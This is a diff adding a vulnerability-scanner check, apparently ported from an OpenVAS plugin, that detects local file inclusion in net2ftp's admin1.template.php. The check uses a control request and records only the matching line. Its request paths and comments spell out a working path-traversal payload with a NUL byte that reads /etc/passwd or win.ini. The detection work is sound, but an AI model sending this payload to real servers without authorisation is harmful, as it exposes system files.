@@ -1,0 +1,125 @@
+# net2ftp — local file inclusion in skins/mobile/admin1.template.php
+#
+# net2ftp builds the path of a skin template from the request parameter net2ftp_globals[application_skinsdir]
+# without checking it. "../" sequences followed by a file name and a NUL byte make the script include and
+# print a file from outside the application, the way the original report did for /etc/passwd.
+#
+# Detection (QoD 75, read-only):
+#   1. GET <root>/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../etc/passwd%00
+#      (and windows/win.ini) under the roots "/net2ftp" and "": 200 and a passwd root line ("root:...:0:0")
+#      or a win.ini section header.
+#   2. Control: the same request for a random absent file must not return that marker, so a server that
+#      answers every request with the same content is not reported.
+# Only the matching line / section header is recorded, never the file body.
+#
+# No CVE is assigned; CVSS is left at the heuristic value of the issue.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_net2ftp_lfi.nasl (GPL-2.0-only).
+# Improvement over the NASL: adds the 200 status check and the absent-file control.
+uid: e2b40ae3-ad91-4c34-bd84-a0c852e1e3a7
+name: "net2ftp admin1.template.php local file inclusion"
+description: |
+  The skin template skins/mobile/admin1.template.php of net2ftp includes the file named by the request
+  parameter net2ftp_globals[application_skinsdir] without restricting it, so "../" sequences read files outside
+  the application. The check requests the page under /net2ftp and the web root with a traversal to /etc/passwd
+  and to windows/win.ini and reports the server when the reply carries the root account line or a win.ini
+  section header. The same request for a random absent file must not return it, so a server that answers every
+  request alike is not reported. Only the matching line is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [net2ftp, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# references: none public
+  # OpenVAS/Greenbone NASL 2010/gb_net2ftp_lfi.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: {status: 0, body: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: init-found
+    action: set_var
+    var_name: found
+    var_value: ""
+
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  # ------------------------------------------- one iteration per root directory and file
+  - id: probe
+    action: http_request
+    loop:
+      over:
+        - {d: "/net2ftp", f: "etc/passwd", ctl: "etc/", pat: "(root:[^:\\n]*:0:0[^\\n]*)"}
+        - {d: "/net2ftp", f: "windows/win.ini", ctl: "windows/", pat: "(\\[(fonts|extensions)\\])"}
+        - {d: "", f: "etc/passwd", ctl: "etc/", pat: "(root:[^:\\n]*:0:0[^\\n]*)"}
+        - {d: "", f: "windows/win.ini", ctl: "windows/", pat: "(\\[(fonts|extensions)\\])"}
+      var: c
+    method: GET
+    port: "{{port}}"
+    path: "{{c.d}}/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../{{c.f}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'found == ""'
+    store_as: hit
+
+  - id: reset-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{c.d}}/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../{{c.ctl}}{{rnd.name}}.ini%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'found == "" && hit.status == 200 && type_of(hit.body) == "string" && ereg(c.pat, hit.body)'
+    store_as: ctl
+
+  - id: judge
+    action: script
+    condition: 'found == "" && hit.status == 200 && ctl.status > 0'
+    store_as: found
+    code: |
+      let bh = if type_of(hit.body) == "string" { hit.body } else { "" };
+      let bc = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let m = eregmatch(c.pat, bh);
+      if m.len() > 1 && !ereg(c.pat, bc) { c.d + ": " + m[1] } else { "" }
+
+  - id: report
+    action: match
+    source: found
+    pattern: ": "
+    condition: 'found != ""'
+    on_match:
+      finding:
+        title: "net2ftp admin1.template.php local file inclusion"
+        description: "A ../ sequence in net2ftp_globals[application_skinsdir] made skins/mobile/admin1.template.php return a system file, while the same request for a random absent file did not."
+        remediation: "Upgrade net2ftp to a release that validates the skin directory parameter, and restrict access to the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "skins/mobile/admin1.template.php with a ../ sequence returned (root path, marker): {{found}}; an absent file did not"
+      stop: true
+
+  # End of the iteration: a request that fails in the next one must not see this reply again.
+  - id: reset-hit
+    action: set_var
+    var_name: hit
+    var_value: {status: 0, body: null}
